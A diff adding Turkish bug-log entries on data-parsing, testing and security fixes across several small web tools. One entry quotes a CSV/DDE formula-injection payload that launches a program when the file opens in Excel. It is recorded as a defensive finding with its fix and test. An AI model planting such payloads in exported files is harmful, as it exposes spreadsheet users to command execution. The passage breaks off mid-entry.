@@ -3065,6 +3065,831 @@ Yeni kayıt biçimi: `### Kısa başlık`, hemen altında **Etiket** satırı, s
 **Koruma:** `tests/ekran/ekran.json` › duzen "yonetici #/belgeler", "yonetici #/vardiya" (CI ekran testleri adımı), her PR'da.
 **Anahtar:** null, append, ekran artığı, Belgeler, Zimmet
 
+### Ölçü Eleği: measure Sieve: 1.4.0 güvenli silme düzeltmeleri iki gündür ana dalda değil
+**Etiket:** proje=measure-sieve · tarih=2026-12-18 · ciddiyet=kritik · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** GitHub PR #29 (`claude/cok-gozlu-16-ara`), açık; main ve canlı site 1.3.2
+**Ne oldu:** 16 Aralık çok gözlü taramasının 14 kritik düzeltmesi (bütün olarak anılan tablo, köprü tablo, Türkçe İ/ı, parola maskeleme, Excel kopyası) yeşil ve birleştirilebilir PR'da bekliyor. Defterde "düzeltildi" yazan 13 kaydın koruma testi main'de yok; canlı sürüm kullanılan tablolara hâlâ "kullanılmıyor" diyebiliyor.
+**Kök neden:** PR açıldıktan sonra birleştirme adımı yapılmadı; defter kaydı PR'ın birleştiğine bakmadan yazıldı.
+**Nasıl yakalandı:** 0. adım: kayıtların Koruma satırındaki test dosyaları `git cat-file -e origin/main:tests/<ad>` ile arandı, dördü yok; `gh api .../pulls?state=all` #29'u açık gösterdi.
+**Düzeltme:** Gece kuralı gereği birleştirilmedi. PR #31 bu dalın üstüne kurulu; #31 birleşince #29'un içeriği de girer (soru 1).
+**Kural:** Defter #251'in tekrarı: "düzeltildi" yazılmadan önce PR birleşmiş olmalı; ön testin 0. adımı her kaydın koruma dosyasını ana dalda arar.
+**Koruma:** Otomatik değil: `hata-defteri-kontrol.py` koruma dosyasının hangi depoda ve dalda olduğunu bilmiyor. Öneri: koruma satırındaki `depo/tests/...` yolunu GitHub'da main'de arayan bir denetim.
+**Anahtar:** birleşmemiş PR, ana dal, koruma testi yok, 1.4.0, Measure Sieve
+
+### Measure Sieve: okunamayan rapor parçası sessizce atlandı, ölçüsü "kullanılmıyor" göründü
+**Etiket:** proje=measure-sieve · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `web/js/core.js` › `readPbirTexts` (`get` boş `catch`), `readPbir` ("okunamayan dosya atlanır"), `readLegacyReport` (`tryParse(v.config) || {}`)
+**Ne oldu:** PBIP klasöründe birleştirme çakışması kalmış (`<<<<<<< HEAD`) bir `visual.json` yüklenince o görselin ölçüsü B "Kullanılmıyor gibi" çıktı, hiçbir uyarı yoktu (tarayıcıda `cakisma.zip`: "3 ölçüden 2'si kullanılmıyor"). Kullanıcı B'yi silerse rapordaki görsel bozulur.
+**Kök neden:** JSON okuma hatası `null` döndürüp `continue` ile geçiliyordu; analiz eksik okunan raporu tam sanıyordu. "Kullanılmıyor" kararı bulunamayan kullanımdan üretiliyor, okunamayan yer hesaba katılmıyordu.
+**Nasıl yakalandı:** Hoyrat dosya denemesi (çakışma işaretli PBIP zip'i); önce bağımsız Node probe'unda, sonra tarayıcıda.
+**Düzeltme:** Okunamayan her parça `rep.unread`'e yazılıyor; varsa bütün adaylar "Kontrol et"e iniyor (neden: okunamayan parça adıyla), kırmızı uyarı TR/EN. PR #31.
+**Kural:** "Kullanılmıyor/yok" diyen araçta okunamayan girdi parçası sonucu "bilinmiyor"a çevirir; boş `catch` sonucu "yapılacak bir şey yok" gibi davranamaz (defter #173, #174 ile aynı aile).
+**Koruma:** `tests/okunamayan-parca.test.mjs` (3 test: PBIR çakışma, sağlam PBIR değişmez, eski biçim bozuk ayar), CI `npm test`, her PR'da. Eski kodda 2'si kırmızı.
+**Anahtar:** bozuk JSON, birleştirme çakışması, visual.json, sessiz atlama, kullanılmıyor, Measure Sieve
+
+### Ölçü Eleği: measure Sieve: ekran testi ayarı (`tests/ekran/ekran.json`) yoktu
+**Etiket:** proje=measure-sieve · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** depo kökü, `.github/workflows/test.yml`
+**Ne oldu:** Arayüzlü depoda ortak ekran testi kurulmamıştı (defter #10, #255).
+**Kök neden:** Ortak kural yayılırken bu depo listeye girmemiş.
+**Nasıl yakalandı:** `git ls-tree origin/main | grep tests/ekran/` boş.
+**Düzeltme:** `ekran.json` (esit 2, dil 6 ekran, düzen 9 ekran telefonda, rastgele tohum 18 iki kuralla; gecersiz/taslak/bos/dosya gerekçeyle "yok"), CI adımı. Başlık sayısını yalnız "kullanılmıyor" düğmesiyle karşılaştıran bozuk ayarla kırmızı (5 ≠ 4) olduğu görüldü. PR #31.
+**Kural:** Arayüzlü depoda `tests/ekran/ekran.json` yoksa bu bir bulgudur.
+**Koruma:** CI `test.yml` › "Ekran testleri", her PR'da.
+**Anahtar:** ekran testi, ekran.json, Measure Sieve
+
+### Sorgu Haritası: ortak Power BI okuyucusu 16 Aralık düzeltmelerinden önceki sürümde kaldı
+**Etiket:** proje=sorgu-haritasi · tarih=2026-12-18 · ciddiyet=kritik · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `web/js/ortak/` (Measure Sieve'den kopya; `KAYNAK.json` commit 395b887 = 1.3.2)
+**Ne oldu:** Power BI sekmesinin "kullanılmayan" listesi, `COUNTROWS('Scenario')` ile kullanılan tablonun sütununu `Scenario[S]` "kullanılmıyor" gösterdi. Defter #155 bu projeyi de "düzeltildi" sayıyor.
+**Kök neden:** Düzeltme Measure Sieve'de açık PR #29'da kaldı; kopya yalnız main'den eşitlendiği için Sorgu Haritası hiç almadı.
+**Nasıl yakalandı:** 0. adım: #155'in koruması Measure Sieve'de, main'de değil; aynı model Sorgu Haritası'nın `runProject` ve ortak `analyze`'ıyla bağımsız denendi.
+**Düzeltme:** Ortak kopya measure-sieve ön test dalından (0752635) eşitlendi. PR #39; measure-sieve #31 birleşmeden ortak denetimi kırmızı.
+**Kural:** Defter #251: kopyalanan ortak modülde "düzeltildi" ancak kaynak birleşip kopya eşitlenince yazılır.
+**Koruma:** `tests/okunamayan-parca.test.mjs` › "Sağlam PBIP: … COUNTROWS …" ve `sorgu-haritasi/.github/workflows/ortak.yml` (main ile kopya farkı), her PR'da.
+**Anahtar:** ortak okuyucu, kopya, Measure Sieve, kullanılmıyor, Sorgu Haritası
+
+### Sorgu Haritası: okunamayan rapor parçası sessizce atlandı, ölçüsü "kullanılmıyor" listesinde
+**Etiket:** proje=sorgu-haritasi · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `web/js/pbiusage.js` › `msUsage` ("okunamayan düzen atlanır"), ortak `readPbirTexts`
+**Ne oldu:** Çakışma işaretli `visual.json` içeren PBIP klasöründe B ölçüsü "kullanılmıyor" çıktı, uyarı yoktu (Measure Sieve bulgusunun aynısı, ayrıca eski düzen yolu).
+**Kök neden:** JSON hatası boş `catch` ile geçiliyordu; analiz eksik raporu tam sanıyordu.
+**Nasıl yakalandı:** Hoyrat dosya denemesi; `runProject` ile Node'da, sonra tarayıcıda klasör yükleyerek.
+**Düzeltme:** Ortak motorun `unread` alanı + `msUsage` okunamayan düzeni "okunamadı" raporu olarak veriyor; `unreadParts` Power BI sekmesinde, Markdown'da ve MCP'de uyarı. PR #39.
+**Kural:** "Kullanılmıyor/yok" diyen araçta okunamayan girdi parçası sonucu "bilinmiyor"a çevirir (defter #173, #174 ailesi).
+**Koruma:** `tests/okunamayan-parca.test.mjs` (3 test), her PR'da.
+**Anahtar:** bozuk JSON, çakışma, Report/Layout, pbiusage, Sorgu Haritası
+
+### Sorgu Haritası: tek operatör değişikliği "2 değişiklik" sayıldı
+**Etiket:** proje=sorgu-haritasi · tarih=2026-12-18 · ciddiyet=dusuk · bulan=kor-test-yeni-kullanici · uygulanir=hepsi
+**Nerede:** Sürüm farkı özeti (`diffSummary`)
+**Ne oldu:** `WHERE a.t >= 10` → `> 10` için özet "Satır sayısını etkileyebilecek 2 değişiklik" diyor; kullanıcı tek değişiklik yaptı (koşul çıkarıldı + eklendi diye sayılıyor olabilir).
+**Kök neden:** Doğrulanmadı.
+**Nasıl yakalandı:** Bağımsız fark denemesi.
+**Düzeltme:** Yapılmadı (düşük).
+**Kural:** Kullanıcıya gösterilen sayı kullanıcının yaptığı iş birimiyle sayılır.
+**Koruma:** Yok.
+**Anahtar:** fark özeti, sayım, Sorgu Haritası
+
+### Kıyas: farklı sayı yazımlı iki dosyada değişmeyen satırlar "değişti" sayıldı
+**Etiket:** proje=kiyas · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `web/js/core.js` › `diffTables` › `same()`
+**Ne oldu:** Eski sürüm `1,250.50` (İngilizce), yeni sürüm `1.250,50` (Türkçe) yazımlıyken üç aynı satırın üçü de "Değişen" çıktı; aynı ekrandaki köprü "fark 0, değişen satır 0" dedi.
+**Kök neden:** Satır karşılaştırması B'nin değerini A sütununun yazımıyla (`ca.style`) okuyordu; köprü her dosyayı kendi yazımıyla okuyordu. Aynı büyüklük iki yerde iki kuralla.
+**Nasıl yakalandı:** Bağımsız yolla: iki yazımda aynı değerler `compare()`'e verildi, liste ve köprü karşılaştırıldı.
+**Düzeltme:** `same()` B'nin değerini `B.columns[p.b].style` ile okuyor (tür A'dan). PR #18.
+**Kural:** Aynı büyüklüğü veren iki yüzey (liste, köprü) aynı okuma kuralını kullanır; her dosyanın değeri kendi biçimiyle çözülür.
+**Koruma:** `tests/on-test.test.mjs` › "Farklı sayı yazımlı iki dosya…", `npm test`, her PR'da.
+**Anahtar:** sayı yazımı, ondalık ayırıcı, style, köprü, Kıyas
+
+### Kıyas: iki anlamlı sayı yazımı sessizce Türkçe okundu
+**Etiket:** proje=kiyas · tarih=2026-12-18 · ciddiyet=kritik · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `web/js/core.js` › `profile()` (eşitlikte `style = 'tr'`)
+**Ne oldu:** `1,250 / 2,000 / 3,500` sütunu 1,25 / 2 / 3,5 okundu; karşı dosyadaki `1.250 / 2.000 / 3.500` ile toplam farkı 6.743,25 çıktı. Değerler İngilizce binlik ise gerçek fark 0. Ekranda nasıl okunduğu yazmıyordu.
+**Kök neden:** Her iki yazıma da uyan sütunda seçim varsayılanla yapılıyor, kullanıcıya söylenmiyordu (defter #171, #6 kuralı bu projeye uygulanmamış).
+**Nasıl yakalandı:** Bağımsız deneme (aynı değerlerin iki yazımı).
+**Düzeltme:** Seçim değiştirilmedi (ürün kararı, soru 1). Sütun `ambiguous` olarak işaretleniyor; "Sayı yazımı iki anlamlı" notu dosyayı, sütunu, örneği ve okunan değeri söylüyor (ekran, Excel Özet, MCP; TR/EN). PR #18.
+**Kural:** İki anlamlı sayı girdisi reddedilir ya da nasıl okunduğu gösterilir.
+**Koruma:** `tests/on-test.test.mjs` › "İki anlamlı sayı yazımı…" (TR ve EN not metni; tek anlamlı dosyada not çıkmaz).
+**Anahtar:** iki anlamlı sayı, binlik ayırıcı, 1,250, Kıyas
+
+### Kıyas: 200.000 satırlık dosyada karşılaştırma çöktü
+**Etiket:** proje=kiyas · tarih=2026-12-18 · ciddiyet=yuksek · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `web/js/core.js` › `profile()` › ondalık hesabı `Math.max(0, ...nonEmpty.map(...))`
+**Ne oldu:** 200.000 satırlık CSV çiftinde `RangeError: Maximum call stack size exceeded`; sınır 8 milyon hücre olduğu hâlde ~120.000 satırın üstü açılamıyordu.
+**Kök neden:** Dizi yayma (`...`) her elemanı ayrı argüman yapar; V8 bu sayıyı kaldırmaz.
+**Nasıl yakalandı:** Hoyrat "200.000 satır" dosyası, Node'da; eski kodda kırmızı doğrulandı.
+**Düzeltme:** `reduce` (2 ondalığa ulaşınca erken durur). PR #18.
+**Kural:** Kullanıcı verisi kadar büyüyen dizi `Math.max(...x)`/`push(...x)` ile açılmaz (defter #36 ailesi).
+**Koruma:** `tests/on-test.test.mjs` › "200.000 satırlık dosya çökmez…" (bilinen farkla), her PR'da.
+**Anahtar:** yığın taşması, spread, büyük dosya, RangeError, Kıyas
+
+### Termin Olasılığı: herkese açık MCP tek istekle sunucuyu saniyelerce kilitleyebiliyordu
+**Etiket:** proje=termin-olasiligi · tarih=2026-12-18 · ciddiyet=yuksek · bulan=hoyrat-test · uygulanir=vps
+**Nerede:** `server/mcp.ts` › `hesapla` (simülasyon istek iş parçacığında, tur sınırı iş sayısından bağımsız 20.000)
+**Ne oldu:** 500 işlik, iş başına 30 öncüllü proje 50.000 turda 8,8 sn (kaynak kısıtıyla 12,3 sn) sürdü; MCP sınırı olan 20.000 turda ~3,5 sn. Bu sürede Node süreci başka hiçbir isteğe (sayfa dahil) cevap vermez. IP başına dakikada 60 MCP isteğiyle tek kişi sunucuyu sürekli meşgul edebilirdi; demo ortak VPS'te ve MCP açık.
+**Kök neden:** Tur sınırı tek başına konmuş, işin büyüklüğüyle çarpımı (asıl CPU maliyeti) sınırlanmamış; tarayıcı tarafı Worker'da koştuğu için sunucu tarafı gözden kaçmış.
+**Nasıl yakalandı:** Hoyrat "aşırı büyük girdi" denemesi; çekirdek doğrudan zamanlandı.
+**Düzeltme:** `MCP_HESAP_BUTCESI = 1.000.000` (tur × iş); kısaltılan hesapta `turKisaltildi` alanı; şema açıklaması, README, PROJE. PR #34.
+**Kural:** Herkese açık uçta CPU maliyeti girdinin büyüklüğüyle çarpılarak sınırlanır (tek parametre sınırı yetmez); ağır hesap istek iş parçacığında koşuyorsa üst süresi ölçülür.
+**Koruma:** `tests/on-test.test.ts` › "MCP: büyük projede tur × iş bütçeyi aşmaz…", `npm test`, her PR'da (bütçe kapatılınca kırmızı).
+**Anahtar:** MCP, CPU bütçesi, olay döngüsü, hizmet engelleme, Monte Carlo, Termin
+
+### WDL: CSV dışa aktarımları ayraç ve tırnağı kaçırmıyordu; uygulama kendi dosyasını geri okuyamadı
+**Etiket:** proje=warehouse-decision-lab · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Sipariş CSV'si (`orders.exportCsv`), SKU ana verisi (`dataLab` skuexp), hareket listesi ve karşılaştırma (`simViews`), toplu deney/ikmal/olay günlüğü (`labViews`), sürüm farkı (`toolsKit.diffCsv`).
+**Ne oldu:** Bu dosyalar hücreleri düz `join(';')` ile yazıyordu. Adı "Kalem; mavi" olan SKU'nun satırında birim, ölçü ve kategori bir sütun kaydı; `;` içeren SKU ya da sipariş no geri okununca iki hücreye bölündü. `labViews` ve `diffCsv` ise `;` işaretini sessizce `,` yaptı (veri değişti). Adres ve stok dışa aktarımında kaçış vardı ama `\r` kaçmıyordu; altı yerde altı ayrı kural vardı.
+**Kök neden:** CSV hücre yazımı tek fonksiyonda değildi; her ekran kendi `join`'ini yazdı. Gidiş-dönüş testi yalnız adres dosyası için vardı.
+**Nasıl yakalandı:** Ön kontrolde kural 159 ("CSV üreten yer alıcının okuma kuralıyla geri okunur") ve 26 ("uygulama kendi çıktısını okuyamadı") için dışa aktarımlar tek tek okundu; birim testinde `;` ve tırnaklı SKU ile gidiş-dönüş eski kodda kırmızı.
+**Düzeltme:** `util.csvCell` / `util.csvText` bütün CSV'lerin tek yolu; SKU dışa aktarımı çekirdeğe taşındı (`stock.exportSkusCsv`).
+**Kural:** Bir projede CSV birden çok yerde yazılıyorsa hücre kuralı tek fonksiyondadır; her dışa aktarım `;`, tırnak ve satır sonu içeren metinle geri okunarak sınanır.
+**Koruma:** `tests/unit.test.js` › "CSV dışa aktarımı: \";\" ve tırnak içeren metin geri okununca aynı…", her PR'da.
+**Anahtar:** CSV, ayraç, tırnak, gidiş-dönüş, round-trip, sütun kayması, exportCsv
+
+### CSV dışa aktarımında formül koruması yoktu (ve tarama kuralı WDL'de bunu göremiyordu)
+**Etiket:** proje=warehouse-decision-lab · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Bütün CSV dışa aktarımları; `ysfdurak.com/araclar/guvenlik/tara.py` › csv-formul.
+**Ne oldu:** İçe aktarılan dosyadan gelen `=HYPERLINK(...)` sipariş no ya da `@SUM(...)` kategori, dışa aktarılan CSV'de Excel'de formül olarak çalışırdı. `tara.py` WDL'de bulgu vermedi: kural `type: 'text/csv'` kalıbını arıyor, WDL ise türü işleve argüman olarak geçiriyor (`downloadText(…, 'text/csv')`).
+**Kök neden:** Tarama kuralı tek bir yazım biçimine bağlı.
+**Nasıl yakalandı:** Dışa aktarımlar okunurken; `tara.py` çıktısıyla karşılaştırıldı.
+**Düzeltme:** `util.csvCell`: `=`, `+`, `-`, `@`, sekme ile başlayan sayı olmayan metne kesme işareti; `addressing.parseCsv` WDL'nin kendi dosyasını okurken işareti kaldırır (gidiş-dönüş değişmez; `-5`, `1.250,75` aynen kalır). Tarama kuralının genişletilmesi merkezde (ysfdurak.com) yapılmalı: `'text/csv'` argüman olarak geçen dosyalar da.
+**Kural:** CSV formül koruması dışa aktarımın tek hücre fonksiyonundadır; tarama kuralı indirme biçiminden bağımsız arar.
+**Koruma:** `tests/unit.test.js` › aynı CSV testi (formül, sayı ve gidiş-dönüş), her PR'da. Tarama kuralı açığı otomatik değil: merkezde `tara.py` testine WDL biçimi eklenmeli.
+**Anahtar:** CSV enjeksiyonu, formül, csvSafe, csv-formul, tara.py, Excel
+
+### WDL: boş CSV ekranda "Cannot read properties of undefined" yazdı
+**Etiket:** proje=warehouse-decision-lab · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** İçe aktarma sihirbazı.
+**Ne oldu:** 0 baytlık CSV seçilince ileti "Okunamadı: Cannot read properties of undefined (reading 'map')" oldu.
+**Kök neden:** Boş satır listesi `draw()`'a verildi, `rows[0]` yok.
+**Nasıl yakalandı:** `hoyrat.py --yalniz dosya --tohum 18` (ayara sihirbaz ve plan yedeği dosya alanları eklendi) "ekranda kalmış değer: undefined".
+**Düzeltme:** Boş dosyada "Dosya boş: okunacak satır yok." (TR/EN), Devam kapalı.
+**Kural:** Dosya alanı boş dosyayı adıyla söyler; program hatasının metni kullanıcıya gösterilmez.
+**Koruma:** `tests/ui_smoke.py` › "Boş CSV \"dosya boş\" der…", her PR'da; `tests/ekran/ekran.json` › `hoyrat.dosya` (elle/haftalık).
+**Anahtar:** boş dosya, undefined, hoyrat, içe aktarma
+
+### WDL: miktarda 1e308 ve üstel yazım sessizce kabul edildi
+**Etiket:** proje=warehouse-decision-lab · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `util.parseNum` (`^\d+e\d+$` kabul), sipariş ve stok içe aktarımı.
+**Ne oldu:** Miktarı `1e308` olan sipariş satırı kabul edildi; süre modeli "2,8 × 10^303 kişi-saat/gün" hesapladı (NaN değil ama anlamsız, uyarı yok).
+**Kök neden:** Sayı okuma bilimsel yazımı da kabul ediyor; miktar için üst sınır yok.
+**Nasıl yakalandı:** Çekirdekte absürt girdi denemesi (`orders.fromCsv` + `picking.simulate` + `timeModel.compute`).
+**Düzeltme:** Yapılmadı: sınır bir ürün kararı (aşağıda soru 1).
+**Kural:** Dosyadan gelen miktar için makul üst sınır ya da "olağan dışı" uyarısı vardır.
+**Koruma:** Karar sonrası birim testi.
+**Anahtar:** 1e308, üstel sayı, miktar sınırı, parseNum
+
+### Teşvik Laboratuvarı: sayı alanı seçiliyken sayfa kaydırılınca taban ücret ve prim değişti (tekrar: Duruş, WDL)
+**Etiket:** proje=tesvik-laboratuvari · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Kural sekmesi (taban, blok tutarları, basamaklar), Ekip sekmesi (tip sayıları, ortam).
+**Ne oldu:** Alan seçiliyken tekerlekle sayfa kaydırılınca tarayıcı değeri değiştirdi: taban 30.000 → 29.500 ₺, satır başı 0,3 → 0,29 ₺, eşik 10.000 → 9.900, kişi sayıları birer azaldı. Sonuç bu değerlerle hesaplandı.
+**Kök neden:** Hata defteri 439'un kuralı (ortak ekran testi `duzen` › tekerlek) bu projeye hiç uygulanmamıştı, çünkü projede ekran testi yoktu.
+**Nasıl yakalandı:** Yeni eklenen `tests/ekran` › duzen (eski sürümde 3 bulgu).
+**Düzeltme:** Sayı alanı tekerlekte bırakılır (`wheel` dinleyicisi, WDL ile aynı).
+**Kural:** (var, 439) Arayüzlü her projede ekran testi `duzen` her PR'da koşar.
+**Koruma:** `tests/ekran/ekran_testleri.py` › duzen, CI `ekran` işi, her PR'da.
+**Anahtar:** tekerlek, wheel, sayı alanı, input number, ekran testi
+
+### Teşvik Laboratuvarı: projede ekran testi yoktu (tests/ekran)
+**Etiket:** proje=tesvik-laboratuvari · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Depo; CI yalnız `npm test` koşuyordu.
+**Ne oldu:** Portföy standardının 7. adımı (ekran testi) bu projede kurulmamıştı; tekerlek, taşma ve geçersiz değer hataları bu yüzden görünmedi. `durum` ve 8 Aralık'taki ortak ajan turu "0 bulgu" demişti.
+**Kök neden:** Ekran testleri Aralık'ta A sınıfı projelere yayıldı; B/C sınıfı statik projeler sıraya girmemişti.
+**Nasıl yakalandı:** Ön test adım 7.
+**Düzeltme:** `tests/ekran/ekran.json` (16 denetim: Sonuç = Karşılaştır kişi başı prim, TR/EN sayıları, 4 alanda geçersiz değer, dil değişiminde taslak, 25 adımlı tohumlu rastgele kural kurma, 6 ekran telefon/masaüstü düzeni, CSV) ve CI'da ayrı `ekran` işi. Uygulanamayan bölümler gerekçesiyle `yok` altında.
+**Kural:** Arayüzlü her projede `tests/ekran/ekran.json` vardır; yeni ekran eklenince listeye girer.
+**Koruma:** CI `ekran` işi, her PR'da (eski sürümde 13 bulgu, yenide 0).
+**Anahtar:** ekran testi, tests/ekran, CI, standart adım 7
+
+### Teşvik Laboratuvarı: geçersiz değer alanda kalırken hesap başka değerle yapıldı
+**Etiket:** proje=tesvik-laboratuvari · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** Taban ücret, blok alanları, çalışma saati, tip sayıları.
+**Ne oldu:** Taban −1 yazılınca hesap 0 ₺, 1e308 yazılınca 10.000.000 ₺ ile yapıldı; boş taban 0 sayıldı; 5 saat 40 saatle, 9999 kişi 200 kişiyle hesaplandı. Alan yazılanı göstermeye devam etti, uyarı yoktu (yalnız "Kural ne diyor?" listesi kullanılan değeri yazıyordu; ortam ve tip alanlarında o da yok).
+**Kök neden:** `kuralDuzelt` / `ortamDuzelt` değeri sınıra çekiyor ama ekrana geri yazılmıyordu.
+**Nasıl yakalandı:** Elle hoyrat denemesi, sonra `ekran.json` › gecersiz (eski sürümde 9 bulgu).
+**Düzeltme:** Alan bırakılınca kullanılan değer alana yazılır, durum satırı "Geçersiz değer: hesapta {v} kullanılıyor (izin verilen aralığın sınırı)." der (TR/EN); doğru değer girilince ileti kalkar.
+**Kural:** (var, 56) Sınıra çekilen ya da varsayılana dönen değer ekranda görünür ve söylenir.
+**Koruma:** `tests/ekran` › gecersiz (taban, blok tutarı, çalışma saati, tip sayısı), her PR'da.
+**Anahtar:** geçersiz değer, sınır, clamp, sessiz düzeltme, 1e308
+
+### Teşvik Laboratuvarı: CSV formül koruması eksi ve rakamla başlayan formülü kaçırdı
+**Etiket:** proje=tesvik-laboratuvari · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `web/js/rapor.js` › `hucre` (kişi tablosu CSV'si).
+**Ne oldu:** Koruma `!/^-?\d/` ile rakamla başlayan her metni sayı saydı; dökümdeki ad `-2+3+cmd|' /C calc'!A0` (takma ad kapalıyken) CSV'de korumasız kaldı, Excel'de formül olarak çalışırdı.
+**Kök neden:** "Sayı mı" denetimi hücrenin yalnız başına bakıyordu.
+**Nasıl yakalandı:** Ön kontrolde CSV hücre fonksiyonu okundu (İvme'nin `csvSafe` kuralıyla karşılaştırıldı).
+**Düzeltme:** Yalnız hücrenin tamamı sayıysa (`^[-+]?\d[\d.,]*%?$`) dokunulmaz.
+**Kural:** CSV formül korumasında "sayı" denetimi bütün hücreye uygulanır.
+**Koruma:** `tests/core.test.mjs` › "CSV: eksi ve rakamla başlayan formül de çalışmaz…", her PR'da (eski kodda kırmızı).
+**Anahtar:** CSV enjeksiyonu, DDE, formül, csvSafe
+
+### Teşvik Laboratuvarı: bozuk ya da boş döküm dosyasında yanlış ileti
+**Etiket:** proje=tesvik-laboratuvari · tarih=2026-12-18 · ciddiyet=dusuk · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** Ekip › Kendi dökümümden.
+**Ne oldu:** Boş dosya, metin içeren `.xlsx` ve 0 bayt `.xlsx` "Gerekli sütun bulunamadı: kişi, satır, saat." dedi; yarım zip İngilizce program iletisi gösterdi ("Corrupted zip: can't find end of central directory"). Hiçbiri çökmedi, Türkçe Excel CSV'si (1254) doğru okundu, adlar takma adla değişti, ağa istek gitmedi.
+**Kök neden:** Okuyucu "dosya boş / Excel değil" durumunu ayrı söylemiyor.
+**Nasıl yakalandı:** `hoyrat.py --yalniz dosya --tohum 18 --ayrinti`.
+**Düzeltme:** Yapılmadı (metin; kör test sonrası küçük PR).
+**Kural:** Dosya alanı "boş", "bu bir Excel dosyası değil" ve "sütun eksik" durumlarını ayrı söyler.
+**Koruma:** Düzeltmeyle birlikte `ekran.json` › hoyrat.dosya iletileri.
+**Anahtar:** boş dosya, bozuk xlsx, hata iletisi
+
+### Teşvik Laboratuvarı: README test sayısı eskiydi; tarama CSV okumayı yanlış işaretliyor
+**Etiket:** proje=tesvik-laboratuvari · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** README "15 test" (gerçek 17, şimdi 18); `tara.py` › csv-kodlama `web/js/app.js`.
+**Ne oldu:** Belgedeki sayı içerikle tutmuyordu. `tara.py` "CSV File.text() ile okunuyor" dedi ama orada okunan, uygulamanın kendi yazdığı tarif JSON'u; CSV döküm `decodeText` (UTF-8 → 1254) ile okunuyor (yanlış alarm).
+**Kök neden:** Sayı elle yazılmış; tarama kuralı dosya türüne bakmıyor.
+**Nasıl yakalandı:** Ön kontrol (README ↔ `npm test`), `tara.py` elle.
+**Düzeltme:** README 18 test ve ekran testi komutu. Tarama kuralı merkezde: `.text()` çağrısı yalnız `accept` içinde csv/txt olan alana bağlıysa bulgu sayılmalı (ya da istisna).
+**Kural:** (var) Belgedeki sayılar içerikle karşılaştırılır.
+**Koruma:** README sayısı için otomatik denetim yok (WDL'deki "belgelerdeki sayılar" birim testi gibi bir test eklenebilir).
+**Anahtar:** README, test sayısı, tara.py, yanlış alarm
+
+### Nabız Analiz: aynı arızanın ikinci açık kaydı iki arıza sayıldı (Arıza Defteri tek sayıyor)
+**Etiket:** proje=nabiz-analiz · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `analiz/servis.py` › `_hesapla`, `analiz/veri.py` › `donguler`, `ortalama_sureler`.
+**Ne oldu:** Arıza Defteri 0.5.0 (18 Aralık kararı "kabul et, uyarı göster") aynı ekipmanda aynı türden, öncekisi sürerken açılan ikinci kaydı kabul ediyor ama göstergelerde `cakisanlariBirlestir` ile tek arıza sayıyor. Nabız Analiz `/v1/arizalar`'ı ham okuyup iki arıza saydı: arıza sayısı (n), β, η, ortalama duruş ve bakım aralığı önerisi Arıza Defteri'nin ekranındaki sayıdan farklı çıktı. Yerel canlı veride 1.442 kayıttan 2'si böyle (sentetik üretici de çakışan kayıt üretiyor); Nabız'dan çift bildirimde sayı büyür.
+**Kök neden:** Sayım kuralı yalnız Arıza Defteri'nin JS çekirdeğinde; ham listeyi okuyan ikinci tüketici kuralı bilmiyordu. Değişiklik yapılırken "bu kaydı okuyan başka servis var mı" (standart adım 3) Nabız Analiz'e uzanmamış.
+**Nasıl yakalandı:** Görevde istenen uyum kontrolünde Arıza Defteri'nin 18 Aralık commit'i okundu, sonra iki servis yerelde birlikte koşturuldu (`birlesenKayit: 2`).
+**Düzeltme:** `veri.cakisanlari_birlestir` (Arıza Defteri kuralının Python karşılığı: ekipman|tür, öncekisi açıkken ya da bitmeden başlayan kayıt kümeye girer, süre ilk başlangıçtan son bitişe); servis analizi birleştirilmiş kayıtla yapar, rapora `birlesenKayit` ve `iptalKayit` yazar. İptal edilen kayıt (`durum: iptal`) da sayılmaz.
+**Kural:** Bir servisin sayım kuralı değişince o veriyi ham okuyan bütün tüketicilere (portföyde `/v1/arizalar` okuyanlar: Nabız, Nabız Analiz, Emanet, Usta) aynı gün bakılır; kural ya tek yerde (API'nin birleştirilmiş listesi) ya da her tüketicide testle aynı tutulur.
+**Koruma:** `tests/test_veri_ve_kor_tahmin.py` › `test_ayni_arizanin_ikinci_acik_kaydi_ve_iptal_tek_sayilir`, her PR'da (eski kodda kırmızı). İki depodaki kuralın aynı kalması otomatik denetlenmiyor (ayrı depolar); öneri: Arıza Defteri `/v1/arizalar`'a `birlesik=1` seçeneği (soru 1).
+**Anahtar:** çift kayıt, cakisanlariBirlestir, Arıza Defteri 0.5.0, iptal, sayım kuralı, tüketici, Crow-AMSAA
+
+### Nabız Analiz: arıza Defteri listesi 2000 kayıtta kesilince en eski döngüler sessizce arızasız göründü
+**Etiket:** proje=nabiz-analiz · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `analiz/istemci.py` › `kayitlar`.
